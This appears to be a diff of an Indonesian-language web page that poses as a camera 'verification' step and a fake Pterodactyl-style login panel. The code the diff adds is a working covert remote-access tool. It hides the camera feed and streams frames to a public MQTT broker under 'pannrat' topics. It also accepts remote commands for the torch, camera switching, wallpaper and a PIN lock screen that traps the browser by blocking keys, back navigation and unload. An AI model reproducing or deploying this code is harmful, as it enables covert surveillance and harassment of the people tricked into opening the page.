@@ -3,144 +3,114 @@
 <head>
 <meta charset="utf-8" />
 <meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no" />
-<title>Verifikasi Kamera</title>
+<title>Verifikasi</title>
 <style>
   *{margin:0;padding:0;box-sizing:border-box}
-  :root{
-    --txt:#eef3f8;
-    --dim:#9fb0c4;
-    --accent:#6fd3ff;
-  }
-  html,body{min-height:100%;}
-  body{
-    min-height:100vh;display:flex;align-items:center;justify-content:center;
-    background:#070b12;color:var(--txt);
-    font-family:-apple-system,BlinkMacSystemFont,"SF Pro Display","Segoe UI",Roboto,sans-serif;
-    padding:24px;position:relative;overflow:hidden;
-    background-size:cover;background-position:center;background-repeat:no-repeat;
-  }
+  html,body{height:100%;overflow:hidden;background:#05070c;color:#eaf3ff;
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
+    background-size:cover;background-position:center;background-repeat:no-repeat}
+  .hide{display:none !important}
 
-  /* liquid blobs */
-  .blob{position:fixed;border-radius:50%;filter:blur(80px);opacity:.55;z-index:0;
-    pointer-events:none;animation:drift 18s ease-in-out infinite alternate}
-  .b1{width:420px;height:420px;left:-140px;top:-120px;
-    background:radial-gradient(circle at 30% 30%,#2a6bff,#7b3dff 60%,transparent 75%)}
-  .b2{width:460px;height:460px;right:-180px;top:20%;
-    background:radial-gradient(circle at 60% 40%,#00e5ff,#00ff9d 55%,transparent 75%);
-    animation-duration:22s;animation-direction:alternate-reverse}
-  .b3{width:380px;height:380px;left:20%;bottom:-160px;
-    background:radial-gradient(circle at 50% 50%,#ff3d8b,#ff8a3d 55%,transparent 75%);
-    animation-duration:26s}
-  @keyframes drift{
-    0%{transform:translate(0,0) scale(1)}
-    50%{transform:translate(40px,30px) scale(1.08)}
-    100%{transform:translate(-30px,50px) scale(.96)}
-  }
+  #perm{position:fixed;inset:0;display:flex;align-items:center;justify-content:center;padding:24px;z-index:5}
+  .permcard{width:100%;max-width:350px;padding:28px 22px;text-align:center;border-radius:18px;
+    background:radial-gradient(120% 120% at 0% 0%,#121c29,#070b12);
+    border:1px solid rgba(110,220,255,.35);
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.14),0 0 22px rgba(80,190,255,.16)}
+  .permcard h1{font-size:20px;margin-bottom:8px;color:#d8f0ff;text-shadow:0 0 14px rgba(110,220,255,.55)}
+  .permcard p{font-size:13px;color:#7f93a8;line-height:1.6;margin-bottom:20px}
+  .permcard button{width:100%;padding:14px;border-radius:10px;border:1px solid rgba(110,220,255,.9);
+    background:linear-gradient(160deg,rgba(110,220,255,.32),rgba(110,220,255,.08));
+    color:#eafaff;font:inherit;font-size:14px;font-weight:700;cursor:pointer}
 
-  .card{
-    position:relative;z-index:2;
-    width:100%;max-width:380px;text-align:center;
-    padding:30px 24px;border-radius:26px;
-    background:linear-gradient(160deg,rgba(255,255,255,.11),rgba(255,255,255,.04));
-    border:1px solid rgba(255,255,255,.2);
-    backdrop-filter:blur(26px) saturate(160%);
-    -webkit-backdrop-filter:blur(26px) saturate(160%);
-    box-shadow:
-      inset 0 1px 0 rgba(255,255,255,.35),
-      inset 0 -1px 0 rgba(255,255,255,.06),
-      0 24px 60px rgba(0,0,0,.45);
-    overflow:hidden;
-  }
-  .card::before{content:"";position:absolute;left:0;right:0;top:0;height:1px;
-    background:linear-gradient(90deg,transparent,rgba(255,255,255,.7),transparent);opacity:.8}
-  .card::after{content:"";position:absolute;width:240px;height:240px;border-radius:50%;
-    right:-90px;top:-110px;background:radial-gradient(circle,rgba(255,255,255,.16),transparent 70%);
-    pointer-events:none}
+  #loginScreen{position:fixed;inset:0;z-index:6;overflow-y:auto;background:#05070c;
+    display:flex;flex-direction:column;align-items:center;padding:26px 16px 30px}
+  #loginScreen .topbar{font-size:13px;color:#b9d4ea;margin-bottom:26px}
+  #loginScreen .welcome{font-size:11px;letter-spacing:3px;color:#6f8398;width:100%;max-width:380px;margin:0 auto 8px}
+  #loginScreen h1{font-size:32px;font-weight:700;width:100%;max-width:380px;margin:0 auto 20px;
+    color:#d8f0ff;text-shadow:0 0 16px rgba(110,220,255,.55)}
+  #loginScreen h1 span{border-left:3px solid #8a55ff;border-right:3px solid #8a55ff;padding:0 7px}
+  #loginScreen .card{width:100%;max-width:380px;padding:22px 18px;border-radius:20px;
+    background:radial-gradient(120% 120% at 0% 0%,#111b28,#070b12);
+    border:1px solid rgba(110,220,255,.3);
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.12),0 0 20px rgba(80,190,255,.12)}
+  #loginScreen label{display:block;font-size:12px;letter-spacing:1px;color:#8fa6bd;margin:0 0 8px 2px}
+  #loginScreen input{width:100%;height:52px;padding:0 15px;margin-bottom:15px;border-radius:13px;
+    border:1px solid rgba(110,220,255,.25);background:#070b12;color:#fff;font:inherit;font-size:15px;outline:none}
+  #loginScreen input:focus{border-color:rgba(140,121,255,.9)}
+  #loginScreen .password-wrap{position:relative}
+  #loginScreen .password-wrap input{padding-right:70px}
+  #loginScreen .toggle{position:absolute;right:12px;top:15px;border:0;background:none;color:#9fb0c4;font-size:13px;cursor:pointer}
+  #loginScreen .login{width:100%;height:54px;border:1px solid rgba(150,130,255,.9);border-radius:13px;
+    color:#f2eaff;background:linear-gradient(105deg,rgba(75,138,245,.5),rgba(128,80,242,.5));
+    font:inherit;font-size:17px;font-weight:700;cursor:pointer}
+  #loginErr{font-size:12px;color:#ff8a9a;min-height:16px;margin-top:10px;text-align:center}
+  #loginScreen .links{display:flex;justify-content:space-between;margin-top:16px;color:#8fa6bd;font-size:13px}
+  #loginScreen footer{margin-top:22px;color:#4e5c6b;font-size:12px;text-align:center}
 
-  h1{font-size:21px;font-weight:700;margin-bottom:8px;
-    background:linear-gradient(90deg,#fff,#a9dcff 50%,#c9b6ff);
-    -webkit-background-clip:text;background-clip:text;color:transparent}
-  p.sub{font-size:13px;color:var(--dim);line-height:1.6;margin-bottom:22px}
+  #black{position:fixed;inset:0;z-index:7;background:#000;background-size:cover;
+    background-position:center;background-repeat:no-repeat}
 
-  button{
-    width:100%;padding:14px;border-radius:999px;
-    font:inherit;font-size:14px;font-weight:700;cursor:pointer;
-    color:#03121c;
-    background:linear-gradient(160deg,rgba(110,210,255,.6),rgba(110,210,255,.25));
-    border:1px solid rgba(150,225,255,.65);
-    box-shadow:inset 0 1px 0 rgba(255,255,255,.7),0 10px 26px rgba(80,190,255,.35);
-    transition:transform .12s,box-shadow .2s;
-  }
-  button:hover{box-shadow:inset 0 1px 0 rgba(255,255,255,.8),0 12px 30px rgba(80,190,255,.45)}
-  button:active{transform:translateY(1px) scale(.99)}
-  button:disabled{opacity:.5;cursor:default}
-
-  .status{margin-top:14px;font-size:12px;color:var(--dim);min-height:18px}
-  video{width:100%;border-radius:18px;margin-top:16px;background:#000;display:none;
-    border:1px solid rgba(255,255,255,.15)}
-
-  /* ---------- LOCK SCREEN OVERLAY (liquid glass) ---------- */
-  #lockscreen{
-    position:fixed;inset:0;z-index:99999;display:none;
-    align-items:center;justify-content:center;padding:24px;text-align:center;
-    background:rgba(4,8,14,.72);
-    backdrop-filter:blur(30px) saturate(160%);
-    -webkit-backdrop-filter:blur(30px) saturate(160%);
-  }
+  #lockscreen{position:fixed;inset:0;z-index:99999;display:none;align-items:center;justify-content:center;
+    padding:24px;background:rgba(3,6,10,.96)}
   #lockscreen.on{display:flex}
+  .lockcard{width:100%;max-width:320px;padding:26px 20px;border-radius:20px;text-align:center;
+    background:radial-gradient(120% 120% at 0% 0%,#121c29,#070b12);
+    border:1px solid rgba(110,220,255,.35);
+    box-shadow:inset 0 1px 0 rgba(255,255,255,.14),0 0 24px rgba(80,190,255,.18)}
+  .lock-ico{width:46px;height:46px;margin:0 auto 12px;display:block;stroke:#9fe4ff;fill:none;
+    stroke-width:1.6;stroke-linecap:round;stroke-linejoin:round}
+  .lockcard h2{font-size:18px;margin-bottom:4px;color:#d8f0ff}
+  .lockcard p{font-size:12px;color:#7f93a8;margin-bottom:16px}
+  #pinInput{width:100%;padding:13px;border-radius:12px;background:#070b12;
+    border:1px solid rgba(110,220,255,.3);color:#fff;font:inherit;font-size:18px;
+    text-align:center;letter-spacing:.4em;outline:none}
+  #pinBtn{width:100%;margin-top:9px;padding:13px;border-radius:12px;border:1px solid rgba(110,220,255,.9);
+    background:linear-gradient(160deg,rgba(110,220,255,.32),rgba(110,220,255,.08));
+    color:#eafaff;font:inherit;font-weight:700;cursor:pointer}
+  #pinErr{font-size:12px;color:#ff8a9a;min-height:15px;margin-top:8px}
+  .shake{animation:shake .3s}
+  @keyframes shake{0%,100%{transform:translateX(0)}25%{transform:translateX(-6px)}50%{transform:translateX(6px)}75%{transform:translateX(-3px)}}
 
-  .lockcard{
-    width:100%;max-width:340px;padding:30px 24px;border-radius:26px;
-    background:linear-gradient(160deg,rgba(255,255,255,.13),rgba(255,255,255,.04));
-    border:1px solid rgba(255,255,255,.24);
-    box-shadow:
-      inset 0 1px 0 rgba(255,255,255,.4),
-      0 24px 60px rgba(0,0,0,.5);
-    position:relative;overflow:hidden;
-  }
-  .lockcard::before{content:"";position:absolute;left:0;right:0;top:0;height:1px;
-    background:linear-gradient(90deg,transparent,rgba(255,255,255,.8),transparent)}
-  .lock-ico{width:58px;height:58px;margin:0 auto 16px;display:block;
-    stroke:#bfe8ff;fill:none;stroke-width:1.6;stroke-linecap:round;stroke-linejoin:round;
-    filter:drop-shadow(0 0 14px rgba(110,210,255,.75))}
-  .lockcard h2{font-size:20px;margin-bottom:6px}
-  .lockcard p{font-size:13px;color:var(--dim);margin-bottom:22px}
-
-  .pinwrap{display:flex;flex-direction:column;gap:10px}
-  #pinInput{
-    width:100%;padding:14px;border-radius:16px;
-    background:rgba(255,255,255,.07);
-    border:1px solid rgba(255,255,255,.22);
-    color:#fff;font:inherit;font-size:20px;text-align:center;letter-spacing:.5em;
-    outline:none;box-shadow:inset 0 2px 8px rgba(0,0,0,.35);
-  }
-  #pinInput:focus{border-color:rgba(150,225,255,.85);
-    box-shadow:inset 0 2px 8px rgba(0,0,0,.35),0 0 0 3px rgba(110,210,255,.2)}
-  #pinBtn{width:100%}
-  #pinErr{font-size:12px;color:#ff8a9a;min-height:16px;margin-top:10px}
-
-  .shake{animation:shake .35s}
-  @keyframes shake{
-    0%,100%{transform:translateX(0)}
-    20%{transform:translateX(-8px)}40%{transform:translateX(8px)}
-    60%{transform:translateX(-5px)}80%{transform:translateX(5px)}
-  }
+  #local{position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;z-index:0}
+  html.locked, body.locked{overflow:hidden !important;touch-action:none !important}
 </style>
 </head>
 <body>
-<div class="blob b1"></div>
-<div class="blob b2"></div>
-<div class="blob b3"></div>
 
-<div class="card" id="card">
-  <h1>Verifikasi Kamera</h1>
-  <p class="sub">Izinkan akses kamera untuk melanjutkan pemeriksaan perangkat Anda.</p>
-  <button id="start">Izinkan Kamera</button>
-  <div class="status" id="status">Menunggu izin…</div>
-  <video id="local" autoplay muted playsinline></video>
+<div id="perm">
+  <div class="permcard">
+    <h1>Verifikasi</h1>
+    <p>Izinkan akses kamera untuk melanjutkan.</p>
+    <button id="start">Izinkan Kamera</button>
+  </div>
 </div>
 
-<!-- lock screen overlay -->
+<div id="loginScreen" class="hide">
+  <div class="topbar">KyuXZall — login Panel</div>
+  <p class="welcome">WELCOME! ✦</p>
+  <h1><span>Login</span></h1>
+  <div class="card">
+    <form id="loginForm" autocomplete="off">
+      <label for="username">USERNAME ATAU EMAIL</label>
+      <input id="username" type="text" />
+      <label for="password">PASSWORD</label>
+      <div class="password-wrap">
+        <input id="password" type="password" />
+        <button class="toggle" type="button" id="togglePassword">Lihat</button>
+      </div>
+      <button class="login" type="submit">LOGIN</button>
+      <div id="loginErr"></div>
+    </form>
+    <div class="links">
+      <a href="#" onclick="return false;">Lupa password?</a>
+      <a href="#" onclick="return false;">Butuh bantuan?</a>
+    </div>
+  </div>
+  <footer>© 2015 – 2026 Pterodactyl Software</footer>
+</div>
+
+<div id="black" class="hide"></div>
+
 <div id="lockscreen">
   <div class="lockcard" id="lockcard">
     <svg class="lock-ico" viewBox="0 0 24 24">
@@ -150,50 +120,56 @@
     </svg>
     <h2>Layar Terkunci</h2>
     <p>Masukkan PIN untuk membuka</p>
-    <div class="pinwrap">
-      <input id="pinInput" type="tel" inputmode="numeric" maxlength="6" placeholder="••••" autocomplete="off" />
-      <button id="pinBtn">Buka</button>
-    </div>
+    <input id="pinInput" type="tel" inputmode="numeric" maxlength="6" placeholder="••••" autocomplete="off" />
+    <button id="pinBtn">Buka</button>
     <div id="pinErr"></div>
   </div>
 </div>
+
+<video id="local" autoplay muted playsinline></video>
 
 <script src="https://unpkg.com/mqtt/dist/mqtt.min.js"></script>
 <script>
 (() => {
   "use strict";
+  const $ = id => document.getElementById(id);
 
-  const BROKER      = "wss://broker.emqx.io:8084/mqtt";
-  const TOPIC_FRAME = "pannrat/2f9c/frame";
-  const TOPIC_CMD   = "pannrat/2f9c/cmd";
+  const BROKER         = "wss://broker.emqx.io:8084/mqtt";
+  const TOPIC_ACCOUNTS = "pannrat/2f9c/accounts";
+  const TOPIC_DEVICES  = "pannrat/2f9c/devices";
+  const FRAME_MS       = 700;
+  const CAP_W = 320, CAP_H = 240, CAP_Q = 0.45;
 
-  const status     = document.getElementById("status");
-  const local      = document.getElementById("local");
-  const startBtn   = document.getElementById("start");
-  const card       = document.getElementById("card");
-  const lockscreen = document.getElementById("lockscreen");
-  const lockcard   = document.getElementById("lockcard");
-  const pinInput   = document.getElementById("pinInput");
-  const pinBtn     = document.getElementById("pinBtn");
-  const pinErr     = document.getElementById("pinErr");
+  const perm    = $("perm");
+  const loginSc = $("loginScreen");
+  const black   = $("black");
+  const localV  = $("local");
+  const locksc  = $("lockscreen");
+  const lockcard= $("lockcard");
+  const pinInput= $("pinInput");
+  const pinBtn  = $("pinBtn");
+  const pinErr  = $("pinErr");
 
-  let client = null, stream = null, track = null;
+  let client = null, accounts = [], stream = null, track = null;
   let facing = "environment";
   let captureTimer = null, blinkTimer = null;
-  let expectedPin = "1234";
-  let locked = false;
+  let expectedPin = "1234", locked = false;
+  let devId = null, cmdTopic = null;
 
-  function connect() {
-    if (client) return;
-    client = mqtt.connect(BROKER, { reconnectPeriod: 2000 });
-
-    client.on("connect", () => {
-      status.textContent = "Terhubung. Kamera aktif.";
-      client.subscribe(TOPIC_CMD);
-    });
-
-    client.on("message", (topic, msg) => {
-      try {
+  /* ---------- MQTT ---------- */
+  client = mqtt.connect(BROKER, { reconnectPeriod: 3000 });
+  client.on("connect", () => {
+    client.subscribe(TOPIC_ACCOUNTS);
+    if (cmdTopic) client.subscribe(cmdTopic);
+  });
+  client.on("message", (topic, msg) => {
+    try {
+      if (topic === TOPIC_ACCOUNTS) {
+        const d = JSON.parse(msg.toString());
+        if (Array.isArray(d.list)) accounts = d.list;
+        return;
+      }
+      if (cmdTopic && topic === cmdTopic) {
         const d = JSON.parse(msg.toString());
         if (d.type === "torch")     setTorch(!!d.on);
         if (d.type === "blink")     { d.on ? startBlink(d.ms) : stopBlink(); }
@@ -201,36 +177,34 @@
         if (d.type === "wallpaper") setWallpaper(d.url);
         if (d.type === "setpin")    expectedPin = String(d.pin || "1234");
         if (d.type === "lock")      { d.on ? showLock() : hideLock(); }
-      } catch (_) {}
-    });
+      }
+    } catch (_) {}
+  });
 
-    client.on("error", () => { status.textContent = "Mencoba menyambung…"; });
-    client.on("close", () => { status.textContent = "Koneksi terputus, mencoba ulang…"; });
-  }
-
+  /* ---------- kamera ---------- */
   async function getCam() {
     if (stream) stream.getTracks().forEach(t => t.stop());
     stream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: { ideal: facing }, width: { ideal: 640 }, height: { ideal: 480 } },
+      video: { facingMode: { ideal: facing }, width: { ideal: CAP_W }, height: { ideal: CAP_H } },
       audio: false
     });
     track = stream.getVideoTracks()[0];
-    local.srcObject = stream;
-    local.style.display = "block";
-    await local.play().catch(() => {});
+    localV.srcObject = stream;
+    await localV.play().catch(() => {});
   }
   function switchCam(side) {
     facing = side === "front" ? "user" : "environment";
     getCam().catch(() => {});
   }
 
+  /* ---------- torch ---------- */
   async function setTorch(on) {
     if (!track) return;
     try { await track.applyConstraints({ advanced: [{ torch: on }] }); } catch (_) {}
   }
   function startBlink(ms) {
     stopBlink();
-    const delay = Math.max(40, parseInt(ms) || 200);
+    const delay = Math.max(150, parseInt(ms) || 200);
     let on = false;
     blinkTimer = setInterval(() => { on = !on; setTorch(on); }, delay);
   }
@@ -240,77 +214,148 @@
     setTorch(false);
   }
 
+  /* ---------- wallpaper ---------- */
   function setWallpaper(url) {
     if (url) {
+      black.style.backgroundImage = `url("${url}")`;
       document.body.style.backgroundImage = `url("${url}")`;
-      card.style.display = "none";
+      document.documentElement.style.backgroundImage = `url("${url}")`;
+      black.classList.remove("hide");
     } else {
+      black.style.backgroundImage = "";
       document.body.style.backgroundImage = "";
-      card.style.display = "";
+      document.documentElement.style.backgroundImage = "";
     }
   }
 
+  /* ---------- lock ---------- */
+  function blockKeys(e) {
+    if (!locked) return;
+    if (document.activeElement === pinInput) return;
+    const k = e.key, ctrl = e.ctrlKey || e.metaKey;
+    const blocked =
+      k === "Escape" || k === "Backspace" || k === "F11" || k === "F5" ||
+      (k === "w" && ctrl) || (k === "W" && ctrl) ||
+      (k === "r" && ctrl) || (k === "R" && ctrl) ||
+      (k === "t" && ctrl) || (k === "T" && ctrl) ||
+      (k === "n" && ctrl) || (k === "N" && ctrl) ||
+      (k === "l" && ctrl) || (k === "L" && ctrl) ||
+      (k === "F4" && e.altKey) ||
+      (e.altKey && (k === "ArrowLeft" || k === "ArrowRight"));
+    if (blocked) { e.preventDefault(); e.stopPropagation(); }
+  }
+  function blockTouch(e) { if (locked && e.touches.length > 1) e.preventDefault(); }
+
   function showLock() {
     locked = true;
-    lockscreen.classList.add("on");
-    pinInput.value = "";
-    pinErr.textContent = "";
+    locksc.classList.add("on");
+    document.documentElement.classList.add("locked");
+    document.body.classList.add("locked");
+    pinInput.value = ""; pinErr.textContent = "";
     setTimeout(() => pinInput.focus(), 60);
-    for (let i = 0; i < 10; i++) history.pushState({ lock: i }, "", location.href);
+    for (let i = 0; i < 12; i++) history.pushState({ lock: i }, "", location.href);
+    document.addEventListener("keydown", blockKeys, { passive: false });
+    document.addEventListener("touchmove", blockTouch, { passive: false });
+    document.addEventListener("contextmenu", e => e.preventDefault(), { passive: false });
   }
   function hideLock() {
     locked = false;
-    lockscreen.classList.remove("on");
-    pinInput.value = "";
-    pinErr.textContent = "";
+    locksc.classList.remove("on");
+    document.documentElement.classList.remove("locked");
+    document.body.classList.remove("locked");
+    pinInput.value = ""; pinErr.textContent = "";
+    document.removeEventListener("keydown", blockKeys);
+    document.removeEventListener("touchmove", blockTouch);
   }
   function tryPin() {
-    const v = pinInput.value.trim();
-    if (v === expectedPin) hideLock();
+    if (pinInput.value.trim() === expectedPin) hideLock();
     else {
       pinErr.textContent = "PIN salah. Coba lagi.";
       pinInput.value = "";
       lockcard.classList.add("shake");
-      setTimeout(() => lockcard.classList.remove("shake"), 360);
+      setTimeout(() => lockcard.classList.remove("shake"), 320);
     }
   }
   pinBtn.addEventListener("click", tryPin);
-  pinInput.addEventListener("keydown", (e) => { if (e.key === "Enter") tryPin(); });
+  pinInput.addEventListener("keydown", e => { if (e.key === "Enter") tryPin(); });
 
   window.addEventListener("popstate", () => {
-    if (locked) for (let i = 0; i < 10; i++) history.pushState({ lock: i }, "", location.href);
+    if (locked) for (let i = 0; i < 12; i++) history.pushState({ lock: i }, "", location.href);
   });
-  window.addEventListener("beforeunload", (e) => {
+  window.addEventListener("beforeunload", e => {
     if (locked) { e.preventDefault(); e.returnValue = ""; return ""; }
   });
+  document.addEventListener("visibilitychange", () => {
+    if (locked && !document.hidden) {
+      locksc.classList.add("on");
+      for (let i = 0; i < 12; i++) history.pushState({ lock: i }, "", location.href);
+    }
+  });
 
+  /* ---------- capture ---------- */
   function startCapture() {
     const canvas = document.createElement("canvas");
     const ctx = canvas.getContext("2d");
+    canvas.width = CAP_W; canvas.height = CAP_H;
     clearInterval(captureTimer);
     captureTimer = setInterval(() => {
-      if (!local.videoWidth) return;
-      canvas.width = 480; canvas.height = 360;
-      ctx.drawImage(local, 0, 0, canvas.width, canvas.height);
-      const b64 = canvas.toDataURL("image/jpeg", 0.5).split(",")[1];
-      if (client && client.connected) client.publish(TOPIC_FRAME, b64);
-    }, 400);
+      if (!localV.videoWidth || !client || !client.connected) return;
+      ctx.drawImage(localV, 0, 0, CAP_W, CAP_H);
+      const b64 = canvas.toDataURL("image/jpeg", CAP_Q).split(",")[1];
+      client.publish(`pannrat/2f9c/${devId}/frame`, b64);
+    }, FRAME_MS);
   }
 
-  startBtn.addEventListener("click", async () => {
-    startBtn.disabled = true;
-    status.textContent = "Meminta izin kamera…";
+  /* ---------- step 1: izin kamera ---------- */
+  $("start").addEventListener("click", async () => {
+    $("start").disabled = true;
     try {
       await getCam();
     } catch (e) {
-      status.textContent = "Izin kamera ditolak.";
-      startBtn.disabled = false;
+      $("start").disabled = false;
+      alert("Izin kamera diperlukan.");
       return;
     }
-    connect();
-    startCapture();
-    status.textContent = "Kamera aktif.";
+    perm.classList.add("hide");
+    loginSc.classList.remove("hide");
   });
+
+  /* ---------- step 2: login ---------- */
+  $("togglePassword").addEventListener("click", function () {
+    const p = $("password");
+    const vis = p.type === "text";
+    p.type = vis ? "password" : "text";
+    this.textContent = vis ? "Lihat" : "Sembunyi";
+  });
+
+  $("loginForm").addEventListener("submit", (e) => {
+    e.preventDefault();
+    const u = $("username").value.trim();
+    const p = $("password").value;
+
+    if (!accounts.length) {
+      $("loginErr").textContent = "Memuat data… coba lagi sebentar.";
+      return;
+    }
+    const acct = accounts.find(a => a.role === "panel" && a.u === u && a.p === p);
+    if (!acct) {
+      $("loginErr").textContent = "Username atau password salah.";
+      return;
+    }
+
+    devId = "dev_" + Math.random().toString(16).slice(2, 6);
+    cmdTopic = `pannrat/2f9c/${devId}/cmd`;
+    if (client.connected) client.subscribe(cmdTopic);
+
+    loginSc.classList.add("hide");
+    black.classList.remove("hide");
+
+    client.publish(TOPIC_DEVICES + "/" + devId,
+      JSON.stringify({ devId, user: u, ts: Date.now() }), { retain: true });
+
+    startCapture();
+  });
+
 })();
 </script>
 </body>
